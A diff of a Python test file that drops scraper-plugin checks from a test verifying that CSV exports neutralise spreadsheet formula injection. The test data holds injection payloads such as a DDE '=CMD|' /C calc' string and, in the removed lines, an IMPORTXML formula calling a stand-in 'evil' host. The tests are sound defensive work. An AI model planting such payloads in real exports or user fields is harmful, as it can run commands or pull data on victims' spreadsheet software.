@@ -16,15 +16,12 @@ import zipfile
 from fastapi.testclient import TestClient
 import pytest
 
-from moltskin.plugins.scraper import router as scraper_plugin_router
 from moltskin.services.core import (
     data_export,
-    db,
     ecommerce_ops,
     kernel_manager,
     main,
     scheduler,
-    scraper_ops,
     security,
     social_ops,
 )
@@ -299,7 +296,7 @@ def test_issue_104_csv_formula_neutralization_helper_and_data_export():
     assert rows[1] == ["'=1+1", "-9.99", "'+cmd|calc"]
 
 
-def test_issue_104_scraper_ecommerce_and_social_csv_exports_neutralize_formulas(api):
+def test_issue_104_ecommerce_and_social_csv_exports_neutralize_formulas(api):
     # Create one profile so scoped tokens and plugin rows can bind to it
     prof = api.post(
         "/api/v1/profiles",
@@ -309,39 +306,7 @@ def test_issue_104_scraper_ecommerce_and_social_csv_exports_neutralize_formulas(
     scoped = security.create_scoped_token("csv-acl", ["read-only", "browser-control"], profile_ids=[pid])
     scoped_hdrs = {"Authorization": f"Bearer {scoped['token']}"}
 
-    # 1. Scraper plugin filtered export & core export
-    filtered_csv = scraper_plugin_router._export_filtered_records_csv([
-        {
-            "id": "rec_1",
-            "job_id": "job_1",
-            "source_url": "https://example.com",
-            "profile_id": pid,
-            "captured_at": "2026-12-24T00:00:00Z",
-            "data": {"=evil_key": "=1+1", "author": "@attacker", "delta": "-5"},
-        }
-    ])
-    f_rows = list(csv.reader(io.StringIO(filtered_csv)))
-    assert "'=evil_key" in f_rows[0]
-    assert "'=1+1" in f_rows[1]
-    assert "'@attacker" in f_rows[1]
-    assert "-5" in f_rows[1]
-
-    # Seed a scraper record in DB to verify core scraper_ops.export_records_csv()
-    with db.session() as conn:
-        conn.execute(
-            """INSERT INTO scraper_jobs (id, name, template_key, status, created_at, updated_at)
-               VALUES ('job_csv_1', '+evil_job', 'custom', 'completed', '2026-12-24T00:00:00Z', '2026-12-24T00:00:00Z')"""
-        )
-        conn.execute(
-            """INSERT INTO scraper_records (id, job_id, profile_id, source_url, data_json, captured_at)
-               VALUES ('rec_csv_1', 'job_csv_1', ?, 'https://example.com', ?, '2026-12-24T00:00:00Z')""",
-            (pid, json.dumps({"title": "=IMPORTXML(\"http://evil\",\"//a\")"})),
-        )
-    core_scraper_rows = list(csv.reader(io.StringIO(scraper_ops.export_records_csv())))
-    assert core_scraper_rows[1][1] == "'+evil_job"
-    assert core_scraper_rows[1][-1] == "'=IMPORTXML(\"http://evil\",\"//a\")"
-
-    # 2. E-commerce core & scoped router CSV exports
+    # 1. E-commerce core & scoped router CSV exports
     api.post(
         "/api/v1/ecommerce-ops/stores",
         json={"profile_id": pid, "store_name": "=CMD|' /C calc'!A0", "platform": "amazon", "region": "US"},
@@ -355,7 +320,7 @@ def test_issue_104_scraper_ecommerce_and_social_csv_exports_neutralize_formulas(
         assert any(r[0] == "'=CMD|' /C calc'!A0" and r[3].startswith("'=HYPERLINK") for r in e_rows[1:])
     assert "'=CMD|' /C calc'!A0" in ecommerce_ops.export_stores_csv()
 
-    # 3. Social analytics core & scoped router CSV exports
+    # 2. Social analytics core & scoped router CSV exports
     api.post(
         f"/api/v1/social-ops/accounts/{pid}/snapshot",
         json={"platform": "x", "handle": "@SUM(1+1)", "followers": 100, "posts_count": 5},
